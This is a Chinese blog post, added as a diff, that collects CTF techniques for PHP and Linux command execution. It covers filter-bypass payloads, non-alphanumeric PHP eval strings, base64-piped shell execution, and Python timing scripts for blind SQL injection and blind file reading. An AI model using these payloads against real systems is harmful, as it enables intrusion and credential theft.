@@ -1,0 +1,242 @@
+{
+  "title": "RCE技巧总结",
+  "date": "2025-08-27T19:06:00+08:00",
+  "lastmod": "2025-09-23T19:10:32+08:00",
+  "draft": false,
+  "url": "/2025/08/27/rce再次整理/",
+  "wordpress_id": 449,
+  "wordpress_source": "https://sun1028.top/2025/08/27/rce%e5%86%8d%e6%ac%a1%e6%95%b4%e7%90%86/",
+  "description": "说在前面 其实是老文章了，但是想到小登都来了，我再好好整整，同时也发现有一些新的姿势，一块整理了不，持续更新  […]",
+  "categories": [
+    "RCE"
+  ],
+  "tags": [
+    "RCE"
+  ]
+}
+
+<h1 class="wp-block-heading">说在前面</h1>
+<p class="wp-block-paragraph">其实是老文章了，但是想到小登都来了，我再好好整整，同时也发现有一些新的姿势，一块整理了不，持续更新</p>
+<h1 class="wp-block-heading">绕过！</h1>
+<p class="wp-block-paragraph">类似于<code>str_replace()('flag','')</code>的过滤我们可以使用双写绕过。<code>flflagag</code>把中间的flag替换为空之后还是flag</p>
+<h2 class="wp-block-heading">过滤空格</h2>
+<pre class="wp-block-preformatted">&lt; 、&lt;&gt;、%09(tab)、%20、$IFS$9、$IFS$1、${IFS}、$IFS等，还可以用{} 比如 {cat,flag}</pre>
+<p class="wp-block-paragraph">$9是当前系统shell进程的第九个参数的持有者，即始终为空字符串</p>
+<p class="wp-block-paragraph">一些编码绕过或者在编码后再{}中也可以通过{,}绕过空格</p>
+<h2 class="wp-block-heading">绕过分号</h2>
+<p class="wp-block-paragraph">过滤了分号的时候可以通过<code>?&gt;</code>闭合，从而让我们进行命令执行，也可以使用include包含，并且不用双引号就可以</p>
+<h2 class="wp-block-heading">敏感字符绕过</h2>
+<p class="wp-block-paragraph">利用编码绕过敏感字符</p>
+<p class="wp-block-paragraph">其中对于<code>$_SERVER['QUERY_STRING']</code>，它验证的时候是不会进行url解码的，但是在GET的时候则会进行url解码，所以我们只需要将关键词进行url编码就能绕过</p>
+<h2 class="wp-block-heading">base64编码绕过</h2>
+<pre class="wp-block-preformatted">base64 [选项] [文件]<br/>使用base64编码进行标准输入/输出<br/>-d --decode解码数据<br/>-w --wrap=字符数 在指定的字符数后自动换行，默认是76.0为禁用自动换行</pre>
+<p class="wp-block-paragraph">利用是要注意管道符</p>
+<pre class="wp-block-preformatted">echo “xxxxxxxxxx”|base64 -d |bash</pre>
+<h2 class="wp-block-heading">Hex编码绕过</h2>
+<p class="wp-block-paragraph">在Linux命令中利用xxd命令，可以将指定文件或标准输出以十六进制存着，也可以把十六进制转换成原来的二进制形式</p>
+<pre class="wp-block-preformatted">参数介绍<br/>-r 逆向转换，将十六进制字符串表示转为实际的数<br/>-p 表示打印，显示<br/>也可以使用$()形式内联执行</pre>
+<h2 class="wp-block-heading">拼接绕过</h2>
+<pre class="wp-block-preformatted">a=s;b=un;$a$b</pre>
+<p class="wp-block-paragraph">也可以利用<code>.</code>进行拼接</p>
+<pre class="wp-block-preformatted">(sy.(st).em)</pre>
+<p class="wp-block-paragraph">引号绕过关键字的过滤</p>
+<pre class="wp-block-preformatted">ca""t  =&gt;  cat</pre>
+<h2 class="wp-block-heading">通配符绕过</h2>
+<p class="wp-block-paragraph">通配符</p>
+<p class="wp-block-paragraph"><code>?</code>：只匹配单个字符</p>
+<p class="wp-block-paragraph"><code>*</code>：自动匹配后续（或者说是匹配一次或多次）</p>
+<pre class="wp-block-preformatted">题目：<br/>&lt;?php<br/>if(isset($_GET['c'])){<br/>    $c=$_GET['c'];<br/>    if(!preg_match("/\;|.*c.*a.*t.*|.*f.*l.*a.*g.*| |[0-9]|\*|.*m.*o.*r.*e.*|.*w.*g.*e.*t.*|.*l.*e.*s.*s.*|.*h.*e.*a.*d.*|.*s.*o.*r.*t.*|.*t.*a.*i.*l.*|.*s.*e.*d.*|.*c.*u.*t.*|.*t.*a.*c.*|.*a.*w.*k.*|.*s.*t.*r.*i.*n.*g.*s.*|.*o.*d.*|.*c.*u.*r.*l.*|.*n.*l.*|.*s.*c.*p.*|.*r.*m.*|\`|\%|\x09|\x26|\&gt;|\&lt;/i", $c)){<br/>        system($c);<br/>    }<br/>}else{<br/>    highlight_file(__FILE__);<br/>}<br/>​<br/>解题思路：<br/>方法一：<br/>    实际上是将单引号的绕过这类的限制了，但我们还可以用之前的那些来绕过<br/>    使用mv函数，先将文件复制为.txt，然后直接访问复制文件即可<br/>    payload：?c=mv${IFS}fl?g.php${IFS}1.txt<br/>   <br/>方法二：<br/>    正则加入了.*尽可能多匹配,flag绕过方式就不可以了，但是可以用？代替，nl也被匹配了<br/>​<br/>比如说cat，.*当出现cat这个整体时才会进行匹配，会尽可能匹配较多字符，ca，c之类的字符不会进行匹配，tac为什么不能用t??,是因为还有一个跟它一样长度的命令top，利用/bin/目录下的命令可以实现<br/>payload：<br/>​<br/>    ?c=/bin/c??${IFS}????????<br/>    ?c=/bin/c??$IFS????????<br/>​</pre>
+<pre class="wp-block-preformatted">题目：<br/>&lt;?php<br/>if(isset($_GET['c'])){<br/>    $c=$_GET['c'];<br/>    if(!preg_match("/\;|[a-z]|\`|\%|\x09|\x26|\&gt;|\&lt;/i", $c)){<br/>        system($c);<br/>    }<br/>}else{<br/>    highlight_file(__FILE__);<br/>}<br/><br/>解题思路：<br/>    /bin目录下存放了大部分可执行的命令<br/>其中有一个命令为base64，相信大家也很熟悉，在linux里面就是将打印输出的字符转化为base64编码.为什么用base64这个命令，是为了让我们的?有更好的指向性说到这里其实大家应该也都差不多了解了我们构造<br/>    ?c=/???/????64 ????.???<br/><br/>前三个问号是/bin，然后base64                最后那一串问号就是遍历寻找flag.php<br/>    得到flag</pre>
+<h2 class="wp-block-heading">反斜杠绕过</h2>
+<p class="wp-block-paragraph">反斜杠在正则匹配中，表示和后面跟的字符是正常字符，不需要转义</p>
+<p class="wp-block-paragraph">和引号绕过的用法其实一样</p>
+<pre class="wp-block-preformatted">ca\t</pre>
+<p class="wp-block-paragraph">也可以使用<code>[]</code>进行绕过</p>
+<pre class="wp-block-preformatted">c[a]t<br/>ph[p]</pre>
+<h2 class="wp-block-heading">PHP短标签</h2>
+<p class="wp-block-paragraph"><code>&lt;?php ?&gt;</code>是php的标签，但有时候会过滤掉php，所以我们就利用到短标签</p>
+<pre class="wp-block-preformatted">&lt;? ?&gt; //相当于&lt;?PHP ?&gt;<br/>&lt;?= ?&gt; //相当于&lt;?PHP echo ... ?&gt;</pre>
+<p class="wp-block-paragraph">注：对于php短标签的使用，对php的版本是有要求的</p>
+<p class="wp-block-paragraph">PHP5.4及以前短标签是不总启用的，其启用与配置文件相关，short_open_tag选项</p>
+<p class="wp-block-paragraph">在php5.4版本以后，短标签是默认开启的，无需修改配置文件即可使用</p>
+<h2 class="wp-block-heading">/dev/null 2&gt;&amp;1（黑洞绕过）</h2>
+<p class="wp-block-paragraph">此作用为：执行某个命令但又不希望在屏幕上显示输出结果，可以将输出重定向到 /dev/null，无论是标准输出还是错误输出（不回显）</p>
+<p class="wp-block-paragraph">使用管道符截断绕过</p>
+<p class="wp-block-paragraph"><code>||</code>或者<code>;</code></p>
+<h3 class="wp-block-heading">/dev :</h3>
+<p class="wp-block-paragraph">在操作系统、驱动程序开发或硬件编程等领域，“dev” 也可以指代 “device”。例如，在 Linux 系统中，“/dev” 目录是一个特殊的目录，用于存放设备文件</p>
+<h3 class="wp-block-heading">输出重定向</h3>
+<p class="wp-block-paragraph">输出重定向的写法是 fd&gt;file 或 fd&gt;&gt;file，&gt; 代表覆盖，&gt;&gt; 代表追加</p>
+<p class="wp-block-paragraph">⽤于将命令的标准输出重定向到指定的⽂件，如果⽂件不存在，则会创建⽂件；如果⽂件已经存在，则</p>
+<p class="wp-block-paragraph">会覆盖⽂件内容</p>
+<h2 class="wp-block-heading">长度限制绕过</h2>
+<h3 class="wp-block-heading">七位</h3>
+<pre class="wp-block-preformatted">&lt;?php<br/>if(strlen($_GET[1])&lt;8){<br/>     echo shell_exec($_GET[1]);<br/>}<br/>?&gt;</pre>
+<p class="wp-block-paragraph">1&gt;a或者w&gt;b分别可以创建a和b两个空文件夹</p>
+<p class="wp-block-paragraph">ls&gt;c会将目录下面的文件名写入到c文件中；ls -t&gt;0会将文件名按照创建的时间倒叙写入0文件中。并且自动换行</p>
+<p class="wp-block-paragraph">\作为转义符，转义之后的”是用来换行分隔，也就是换行也是连接的</p>
+<pre class="wp-block-preformatted">ca\<br/>t<br/>就代表是cat</pre>
+<h3 class="wp-block-heading">利用ls -t和&gt;以及换行符绕过长度限制执行命令</h3>
+<p class="wp-block-paragraph"><code>\</code>是指换行 <code>ls -t</code>将文件按时间排序输出 <code>sh</code>命令可以从一个文件中读取命令来执行</p>
+<p class="wp-block-paragraph">所以可以这样构造</p>
+<p class="wp-block-paragraph">假设我产要写入&lt;?php echo phpinfo();</p>
+<p class="wp-block-paragraph">echo PD9waHAgcGhwaW5mbygpOw== | base64 -d &gt;1.php</p>
+<pre class="wp-block-preformatted">w&gt;hp<br/>w&gt;1.p\\<br/>w&gt;d\&gt;\\<br/>w&gt;\-\\<br/>w&gt;e64\\<br/>w&gt;bas\\<br/>w&gt;=\|\\<br/>w&gt;w=\\<br/>w&gt;gpO\\<br/>w&gt;mby\\<br/>w&gt;aW5\\<br/>w&gt;Ghw\\<br/>w&gt;Agc\\<br/>w&gt;waH\\<br/>w&gt;PD9\\<br/>w&gt;o\ \\<br/>w&gt;ech\\<br/><br/>ls -t&gt;0<br/><br/>sh 0</pre>
+<h3 class="wp-block-heading">五位</h3>
+<pre class="wp-block-preformatted">&lt;?php<br/>$command = $_GET['com'];<br/>if (isset($command) &amp;&amp; strlen($command) &lt;= 5) {<br/>    system($command);<br/>} else {<br/>    print("你小子干什么呢？");<br/>}</pre>
+<pre class="wp-block-preformatted">?com=nl /*<br/>也可以利用重定向，如果无回显的话<br/>?com=ls &gt;a</pre>
+<p class="wp-block-paragraph">利用重定向</p>
+<pre class="wp-block-preformatted">&gt;ls\\<br/>ls&gt;a<br/>&gt;\ \\<br/>&gt;-t\\<br/>&gt;\&gt;0<br/><br/>ls&gt;&gt;a0</pre>
+<h3 class="wp-block-heading">四位</h3>
+<pre class="wp-block-preformatted">&gt;f\&gt;<br/>&gt;ht-<br/>&gt;sl<br/>&gt;dir<br/>*&gt;v<br/>&gt;rev<br/>*v&gt;0<br/><br/>cat 0</pre>
+<h2 class="wp-block-heading">临时文件绕过和/bin执行</h2>
+<pre class="wp-block-preformatted">题目：<br/>&lt;?php<br/>if(isset($_GET['c'])){<br/>    $c=$_GET['c'];<br/>    if(!preg_match("/\;|[a-z]|[0-9]|\\$|\(|\{|\'|\"|\`|\%|\x09|\x26|\&gt;|\&lt;/i", $c)){<br/>        system($c);<br/>    }<br/>}else{<br/>    highlight_file(__FILE__);<br/>}<br/><br/>解题思路：过滤了分号，字母，数字等等符号<br/>本题没有过滤符号.(点)，因此可以想到linux中该符号.(点)的用法，与source命令用法相同：linxu中source命令和.(点)<br/>总体分析后，可以post上传一个php文件，内容为所需执行的linux指令，然后使用glob通配符和.(点)来将其中的内容以linux指令的形式来进行执行。</pre>
+<p class="wp-block-paragraph">第一种方法就是经典做法：</p>
+<p class="wp-block-paragraph">这是一个上传文件的模版 向指定url的服务器上传文件 然后服务器会自动将上传的文件放置指定目录 在linux里面临时存放文件的目录可能会被定时删除 这个目录是/tmp，然后一般网页文件会命名为php???，后面是随机的字母，即：/tmp/phpXXXXXX 所以我们需要规定一个范围[@-[],从@-[就是26个字母大写的 php生成临时文件名是随机的，最后一个字符不一定是大写字母，不过多尝试几次也就行了</p>
+<p class="wp-block-paragraph">构造一个 post 请求并上传文件。由于没有过滤 “ . ”（点），所以通过执行文件中的 Linux 命令获取 flag。 Linux 中 .（点）命令，或者叫 period，它的作用和 source 命令一样，就是用当前的 shell 执行一个文件中的命令</p>
+<pre class="wp-block-preformatted">&lt;!DOCTYPE html&gt;<br/>&lt;html lang="en"&gt;<br/>&lt;head&gt;<br/>    &lt;meta charset="UTF-8"&gt;<br/>    &lt;meta name="viewport" content="width=device-width, initial-scale=1.0"&gt;<br/>    &lt;title&gt;POST数据包POC&lt;/title&gt;<br/>&lt;/head&gt;<br/>&lt;body&gt;<br/>&lt;form action="https://98440fe8-a273-4022-aca2-46ade8e36e24.challenge.ctf.show/" method="post" enctype="multipart/form-data"&gt;<br/>    &lt;!--链接是当前打开的题目链接--&gt;<br/>    &lt;label for="file"&gt;文件名：&lt;/label&gt;<br/>    &lt;input type="file" name="file" id="file"&gt;&lt;br&gt;<br/>    &lt;input type="submit" name="submit" value="提交"&gt;<br/>&lt;/form&gt;<br/>&lt;/body&gt;<br/>&lt;/html&gt;</pre>
+<p class="wp-block-paragraph">然后要上传的文件内容</p>
+<pre class="wp-block-preformatted">#!/bin/sh<br/>ls</pre>
+<p class="wp-block-paragraph">抓包过程中构造：</p>
+<pre class="wp-block-preformatted">?c=.%20/???/???[@-[]</pre>
+<p class="wp-block-paragraph">为什么要构造这个呢？解释一下</p>
+<p class="wp-block-paragraph"><code>.</code>又叫<code>period</code>，他的作用和source一样，就是用当前的shell执行一个文件中的命令，比如运行的shell是bash，那么<code>. file</code>的意思就是用bash来执行file文件中的命令</p>
+<p class="wp-block-paragraph">同时不需要文件有x权限，只要我们能上传我们可控的文件就可以，就是所做的，发送一个上传文件的POST包，此时PHP会将我们上传的文件保存在临时文件夹中，默认的文件名就是<code>tem/phpXXXXXX</code>，文件后六个字符是随机的大小写字母</p>
+<p class="wp-block-paragraph">但是只要PHP生成的临时文件含有大写字母，那么我们看ascii表，就可以看到大写字母位于<code>@</code>和<code>[</code>之间，所以可以用<code>[@-[]</code>表示大写字母</p>
+<p class="wp-block-paragraph">要多试几次，因为不一定生成的临时文件最后一个是大写字母</p>
+<p class="wp-block-paragraph">第二种方法：</p>
+<p class="wp-block-paragraph">使用八进制，在linu系统中</p>
+<p class="wp-block-paragraph">比如<code>$'\154\163'</code>就会执行<code>ls</code></p>
+<p class="wp-block-paragraph">解释一下：</p>
+<p class="wp-block-paragraph">首先，<code>$ </code>符号在命令行中通常用来表示命令提示符，表示后续的内容是要在命令行中执行的，<code>%27</code> 是对单引号字符<code>'</code>的 URL 编码表示。URL 编码是一种将特殊字符转换成百分号<code>%</code>后跟两位十六进制数的表示方式。在这个例子中，<code>%27</code> 表示字符<code>'</code></p>
+<p class="wp-block-paragraph">然后，<code>\143\141\164 </code>是对字符串 <code>cat</code> 的八进制编码表示。在八进制编码中，\ 后面跟着三个数字表示一个字符的八进制 ASCII 值。在这个例子中，<code>\143 </code>表示字符 <code>c</code>，<code>\141 </code>表示字符 <code>a</code>，<code>\164 </code>表示字符 <code>t</code></p>
+<p class="wp-block-paragraph">第三种方法：</p>
+<p class="wp-block-paragraph">使用<code>/usr/bin/bzip2</code>对文件进行压缩，即<code>?c=/???/???/????2 ????.???</code>最后访问/flag.php.bz2即可</p>
+<p class="wp-block-paragraph">也可以用<code>/bin/base64</code>去读取</p>
+<h2 class="wp-block-heading">glob遍历文件名</h2>
+<pre class="wp-block-preformatted">c=?&gt;&lt;?php<br/>	$a=new DirectoryIterator("glob:///*");<br/>foreach($a as $f)<br/>{echo($f-&gt;__toString().' ');<br/>}<br/>exit(0);<br/>?&gt;</pre>
+<p class="wp-block-paragraph">闭合，说白了就是调用php原生类去遍历文件目录</p>
+<h2 class="wp-block-heading">内敛执行</h2>
+<p class="wp-block-paragraph">括号被过滤了可用</p>
+<pre class="wp-block-preformatted">cat$IFS$9`ls`<br/><br/>cat$IFS$9$(ls)<br/>等价<br/>将``或$()内命令的输出作为输入执行</pre>
+<h2 class="wp-block-heading">FFI</h2>
+<p class="wp-block-paragraph">FFI（Foreign Function Interface），即外部函数接口，是指在一种语言里调用另一种语言代码的技术。PHP的FFI扩展就是一个让你在PHP里调用C代码的技术。</p>
+<p class="wp-block-paragraph">通过FFI，可以实现调用system函数，从而将flag直接写入一个新建的文本文件中，然后访问这个文本文件，获得flag</p>
+<pre class="wp-block-preformatted">$ffi = FFI::cdef("int system(const char *command);");//创建一个system对象<br/>$a='/readflag &gt; 1.txt';//没有回显的<br/>$ffi-&gt;system($a);//通过$ffi去调用system函数<br/>exit();</pre>
+<h2 class="wp-block-heading">无字母数字RCE</h2>
+<pre class="wp-block-preformatted">&lt;?php<br/>if(!preg_match('/[a-z0-9]/is',$_GET['shell'])) {<br/>eval($_GET['shell']);<br/>}</pre>
+<p class="wp-block-paragraph">主要就是利用两种方法进行绕过</p>
+<p class="wp-block-paragraph">异或和取反</p>
+<h2 class="wp-block-heading">异或</h2>
+<p class="wp-block-paragraph">PHP中就是利用，两个字符串执行异或操作后，得到一个新的字符串，异或得到我们想要的字母即可，一般是使用特殊符号</p>
+<p class="wp-block-paragraph">脚本后面会写上的，自己不想就贴个别人的脚本，会自己研究去写个全的的</p>
+<h2 class="wp-block-heading">取反</h2>
+<p class="wp-block-paragraph">位运算中的取反，就是利用UTF-8编码的某个字符取出来，比如<code>'和'{2}</code>的结果是<code>"\x8c"</code>，其取反即为字母<code>s</code></p>
+<pre class="wp-block-preformatted">echo ~('瞰'{1});    // a<br/>echo ~('和'{2});    // s<br/>echo ~('和'{2});    // s<br/>echo ~('的'{1});    // e<br/>echo ~('半'{1});    // r<br/>echo ~('始'{2});    // t</pre>
+<p class="wp-block-paragraph">脚本也是一样后面会供上自己的</p>
+<h2 class="wp-block-heading">URL编码取反绕过</h2>
+<p class="wp-block-paragraph">即先取反在编码</p>
+<h2 class="wp-block-heading">Liunx的bash变量绕过</h2>
+<pre class="wp-block-preformatted">构造nl flag.php<br/> payload:${PATH:14:1}${PATH:5:1}</pre>
+<h3 class="wp-block-heading">过滤了数字</h3>
+<pre class="wp-block-preformatted">过滤了数字时：payload:${PATH:~A}${PWD:~A} ????.???</pre>
+<p class="wp-block-paragraph">可自行去kali里测试</p>
+<p class="wp-block-paragraph">${HOME}默认是/root</p>
+<p class="wp-block-paragraph">${PWD::${#SHLVL}}???${PWD::${#SHLVL}}?${USER:~A}? ????.???</p>
+<p class="wp-block-paragraph">${PWD::${#SHLVL}} 就等同于斜杠 /，${#RANDOM} 的值可能是 4 或者 5</p>
+<p class="wp-block-paragraph">就是利用${PATH}，${HOME}，${SHLVL}等去构造像是/bin/base64这样的</p>
+<p class="wp-block-paragraph">SHLVL 被过滤掉，可以使用 ${##} 或者 ${#?} 代替</p>
+<pre class="wp-block-preformatted">echo ${#?}  //1<br/><br/>$?<br/>用途：上一条命令执行结束后的传回值。通常0代表执行成功，非0代表执行有误。</pre>
+<h2 class="wp-block-heading">自增绕过</h2>
+<p class="wp-block-paragraph">这个原来一直没搞懂</p>
+<p class="wp-block-paragraph">首先在php文档中，有一个关于php自增的小特性</p>
+<p class="wp-block-paragraph">就是<code>'a'++ =&gt; 'b'</code>，<code>'b'++ =&gt; 'c'</code>… 所以，我们只要能拿到一个变量，其值为<code>a</code>，通过自增操作即可获得a-z中所有字符</p>
+<p class="wp-block-paragraph">那么要拿到怎么才能拿到一个变量呢</p>
+<p class="wp-block-paragraph">数组（Array）既有A又有a，也就等于我们可以拿到a-z和A-Z</p>
+<p class="wp-block-paragraph">在php中强制连接数组和字符串，数组就会被转成字符串，取字符串的第一个字母，就是A</p>
+<p class="wp-block-paragraph">像是这种</p>
+<pre class="wp-block-preformatted">!preg_match("/[a-zA-Z0-9@#%^&amp;*:{}\-&lt;\?&gt;\"|`~\\\\]/",$code)</pre>
+<p class="wp-block-paragraph">取反和异或都被禁了，但是<code>[]+$</code>没过滤完全，就可以去考虑自增绕过</p>
+<p class="wp-block-paragraph">php弱语言，其中单个_或多个下划线也可作为变量名</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>$_='S';<br/>$_++;<br/>echo($_);<br/>//"T"</pre>
+<p class="wp-block-paragraph">也可用不可见字符替换变量名称</p>
+<p class="wp-block-paragraph">也就是数字转为字符串后是Array，我们可以利用切片取A，然后就可以自增获得A-Z</p>
+<p class="wp-block-paragraph">在查找资料的时候，看到有1/_=INF，可以构造NAN</p>
+<pre class="wp-block-preformatted">解释一下，在php中_并不是一个预定义的长了或特殊符号，这里如果把_看作数字变量，假设_的值是0，那么执行1/_结果就会是INF，表示无穷大</pre>
+<p class="wp-block-paragraph"><code>_/_</code>同理，就会变成0/0，返回的是NAN</p>
+<p class="wp-block-paragraph">这样获得N,离O就很近了，可以去构造POST</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>//获取N<br/>$_=(_/_)._;<br/>$_=$_[_];<br/>//自增到O并储存O<br/>$__=++$_;<br/>//自增到P并储存PO<br/>$__=++$_.$__;<br/>//获取_POST<br/>$_++;$_++;<br/>var_dump($_=$__.++$_.++$_);<br/>//得到$_POST[_]($_POST[__])<br/>//$$_[_]($$_[__]);<br/><br/>一步步看懂就可以了<br/>?shell=$_=(_/_)._;$_=$_[_];$__=++$_;$__=++$_.$__;$_++;$_++;$_=_.$__.++$_.++$_;$$_[_]($$_[__]);<br/>url编码记得对加号进行编码，不然会被当做空格<br/>?shell=%24_%3D(_%2F_)._%3B%24_%3D%24_%5B_%5D%3B%24__%3D%2B%2B%24_%3B%24__%3D%2B%2B%24_.%24__%3B%24_%2B%2B%3B%24_%2B%2B%3B%24_%3D_.%24__.%2B%2B%24_.%2B%2B%24_%3B%24%24_%5B_%5D(%24%24_%5B__%5D)%3B</pre>
+<p class="wp-block-paragraph">当然可以构造的还有好多，也可以去构造GET</p>
+<pre class="wp-block-preformatted">有数字无字母情况<br/>?cmd=$_=[]._;$__=$_[1];$_=$_[0];$_++;$_1=++$_;$_++;$_++;$_++;$_++;$_=$_1.++$_.$__;$_=_.$_(71).$_(69).$_(84);$$_[6]($$_[9]);<br/>//长度118    $_GET[6]($_GET[9])<br/>url编码：<br/>?cmd=%24_%3D%5B%5D._%3B%24__%3D%24_%5B1%5D%3B%24_%3D%24_%5B0%5D%3B%24_%2B%2B%3B%24_1%3D%2B%2B%24_%3B%24_%2B%2B%3B%24_%2B%2B%3B%24_%2B%2B%3B%24_%2B%2B%3B%24_%3D%24_1.%2B%2B%24_.%24__%3B%24_%3D_.%24_(71).%24_(69).%24_(84)%3B%24%24_%5B1%5D(%24%24_%5B2%5D)%3B&amp;6=system&amp;9=ls</pre>
+<pre class="wp-block-preformatted">无数字字母<br/>?cmd=$_=[]._;$__=$_['!'==','];$__++;$__++;$__++;$___=++$__;++$__;$___=++$__.$___;++$__;++$__;++$__;++$__;++$__;++$__;++$__;++$__;++$__;++$__;++$__;++$__;$___=$___.++$__;$_='_'.$___;$$_[_]($$_[__]); <br/>//$_GET[_]($_GET[__]), 以便get传参, 参数名为_和__, 传参：?_=system&amp;__=ls<br/>url编码：<br/>?cmd=%24_%3D%5B%5D._%3B%24__%3D%24_%5B'!'%3D%3D'%2C'%5D%3B%24__%2B%2B%3B%24__%2B%2B%3B%24__%2B%2B%3B%24___%3D%2B%2B%24__%3B%2B%2B%24__%3B%24___%3D%2B%2B%24__.%24___%3B%2B%2B%24__%3B%2B%2B%24__%3B%2B%2B%24__%3B%2B%2B%24__%3B%2B%2B%24__%3B%2B%2B%24__%3B%2B%2B%24__%3B%2B%2B%24__%3B%2B%2B%24__%3B%2B%2B%24__%3B%2B%2B%24__%3B%2B%2B%24__%3B%24___%3D%24___.%2B%2B%24__%3B%24_%3D'_'.%24___%3B%24%24_%5B_%5D(%24%24_%5B__%5D)%3B%20&amp;_=system&amp;__=ls</pre>
+<h2 class="wp-block-heading">Liunx下的</h2>
+<p class="wp-block-paragraph">用于构造八进制</p>
+<pre class="wp-block-preformatted">'$(())',  # 0 <br/>'$((~$(($((~$(())))$((~$(())))))))',  # 1 <br/>'$((~$(($((~$(())))$((~$(())))$((~$(())))))))',  # 2 <br/>'$((~$(($((~$(())))$((~$(())))$((~$(())))$((~$(())))))))',  # 3 <br/>'$((~$(($((~$(())))$((~$(())))$((~$(())))$((~$(())))$((~$(())))))))',  # 4<br/>'$((~$(($((~$(())))$((~$(())))$((~$(())))$((~$(())))$((~$(())))$((~$(())))))))',  # 5  '$((~$(($((~$(())))$((~$(())))$((~$(())))$((~$(())))$((~$(())))$((~$(())))$((~$(())))))))',  # 6   '$((~$(($((~$(())))$((~$(())))$((~$(())))$((~$(())))$((~$(())))$((~$(())))$((~$(())))$((~$(())))))))',  # 7 </pre>
+<h2 class="wp-block-heading">过滤了_</h2>
+<p class="wp-block-paragraph">异或和取反仍然可以使用，也没用到_</p>
+<h2 class="wp-block-heading">$被过滤</h2>
+<p class="wp-block-paragraph">看到P牛的文章</p>
+<p class="wp-block-paragraph">PHP7之前是不允许使用<code>($a)();</code>这样的方法执行动态函数的，之后就可以使用了</p>
+<p class="wp-block-paragraph">其中第一个括号可以是任意的PHP表达式</p>
+<pre class="wp-block-preformatted">('phpinfo')();<br/>(~%8F%97%8F%96%91%99%90)();<br/>url编码后的</pre>
+<h1 class="wp-block-heading">无回显RCE</h1>
+<h2 class="wp-block-heading">反弹shell</h2>
+<p class="wp-block-paragraph">参考我原来的文章</p>
+<h2 class="wp-block-heading">数据外带</h2>
+<p class="wp-block-paragraph">用dns或者自己的服务器就可以</p>
+<h2 class="wp-block-heading">盲注</h2>
+<pre class="wp-block-preformatted">import requests<br/>import string<br/>import time<br/><br/># 目标URL（示例：一个存在时间盲注的Web接口）<br/>target_url = "http://example.com/vulnerable.php?id=1' AND IF(SUBSTRING((SELECT password FROM users LIMIT 1),{pos},1)='{char}',SLEEP(2),0)-- -"<br/><br/># 可用的字符集（可根据实际情况调整）<br/>charset = string.ascii_letters + string.digits + "{}_@#$%^&amp;*()"  # 字母、数字、常见符号<br/><br/># 存储爆破结果<br/>result = ""<br/><br/># 最大尝试长度（防止无限循环）<br/>max_length = 50<br/><br/># 请求超时设置（要大于SLEEP时间）<br/>timeout = 3<br/><br/># 代理设置（可选，用于调试Burp Suite）<br/>proxies = {<br/>    'http': 'http://127.0.0.1:8080',<br/>    'https': 'http://127.0.0.1:8080'<br/>}<br/><br/>for i in range(1, max_length + 1):<br/>    found_char = False  # 标记是否找到当前字符<br/>    <br/>    for char in charset:<br/>        # 构造Payload（替换 {pos} 和 {char}）<br/>        payload = target_url.format(pos=i, char=char)<br/>        <br/>        try:<br/>            start_time = time.time()<br/>            <br/>            # 发送请求（可取消代理注释）<br/>            response = requests.get(<br/>                payload,<br/>                timeout=timeout,<br/>                # proxies=proxies  # 如果需要Burp Suite抓包，取消注释<br/>            )<br/>            <br/>            end_time = time.time()<br/>            elapsed_time = end_time - start_time<br/>            <br/>            # 如果响应时间明显较长，说明字符匹配<br/>            if elapsed_time &gt;= 2:  # 2秒是SLEEP的延迟<br/>                result += char<br/>                found_char = True<br/>                print(f"[+] Found: {result}")<br/>                break<br/>        <br/>        except requests.exceptions.RequestException as e:<br/>            print(f"[-] Error: {e}")<br/>            continue<br/>    <br/>    # 如果当前字符没找到，可能已到末尾<br/>    if not found_char:<br/>        print("[!] No more characters found.")<br/>        break<br/><br/>print(f"\n[+] Final result: {result}")</pre>
+<pre class="wp-block-preformatted">#author：0raN9e<br/><br/>import requests<br/>import string<br/>import time<br/><br/>url = 'http://127.0.0.1/1.php?c='<br/>dic = string.printable[:-6]<br/>flag = ''<br/><br/>for i in range(1, 50):<br/>    judge = 0<br/>    for j in dic:<br/>        now = f'{url}a=$(cat /flag | head -1 | cut -b {i});if [ $a = {j} ];then sleep 2;fi'<br/>        start = time.time()<br/>        r = requests.get(now)<br/>        end = time.time()<br/>        if int(end) - int(start) &gt; 1:<br/>            judge = 1<br/>            flag += j<br/>            print(flag)<br/>            break<br/>    if judge == 0:<br/>        break<br/><br/>print(flag)</pre>
+<h1 class="wp-block-heading">无参数RCE</h1>
+<pre class="wp-block-preformatted">if(';' === preg_replace('/[^\W]+\((?R)?\)/', '', $_GET['cmd'])) {    <br/>    eval($_GET['cmd']);<br/>}</pre>
+<p class="wp-block-paragraph">这样我们就没法使用参数了，但是可以调用函数</p>
+<h2 class="wp-block-heading">全局变量</h2>
+<pre class="wp-block-preformatted">PHP 超级全局变量列表:<br/><br/>$GLOBALS<br/><br/>$_SERVER<br/><br/>$_REQUEST<br/><br/>$_POST<br/><br/>$_GET<br/><br/>$_FILES<br/><br/>$_ENV<br/><br/>$_COOKIE<br/><br/>$_SESSION</pre>
+<h2 class="wp-block-heading">getenv()</h2>
+<p class="wp-block-paragraph">getenv — 获取单个或者全部环境变量</p>
+<p class="wp-block-paragraph">参数name</p>
+<p class="wp-block-paragraph">getenv(name)可以利用此函数获取一个名为name环境变量的值</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>$ip = getenv(phpinfo());<br/>var_dump($ip);<br/>//phpinfo() 获取全部的环境变量</pre>
+<p class="wp-block-paragraph">PATH也可以</p>
+<h2 class="wp-block-heading">session_id</h2>
+<p class="wp-block-paragraph">就是从Cookie下手</p>
+<p class="wp-block-paragraph">利用http headers传参，容易想到cookie传递参数，其中session_id()函数，可以用来获取或配置当前会话的ID，并且值我们是可控的，文件会话管理器仅允许会话 ID 中使用以下字符：a-z A-Z 0-9 ,（逗号）和 – 减号 ，我们可以使用十六进制传入，之后使用<code>hex2bin()</code>函数转换即可。但是使用<code>session_id</code>的时候必须要开启<code>session</code>才可以，需要<code>session_start</code></p>
+<pre class="wp-block-preformatted">?code=eval(hex2bin(session_id(session_start())));</pre>
+<p class="wp-block-paragraph">然后在cookie中传入PHPSESSID</p>
+<p class="wp-block-paragraph">至于PHPSESSID是什么不用解释了吧</p>
+<p class="wp-block-paragraph">PHPSESSID=phpinfo()%2b</p>
+<h2 class="wp-block-heading">getallheaders()</h2>
+<p class="wp-block-paragraph">getallheaders — 获取全部 HTTP 请求 header</p>
+<p class="wp-block-paragraph">也就是返回当前请求的所有请求头信息</p>
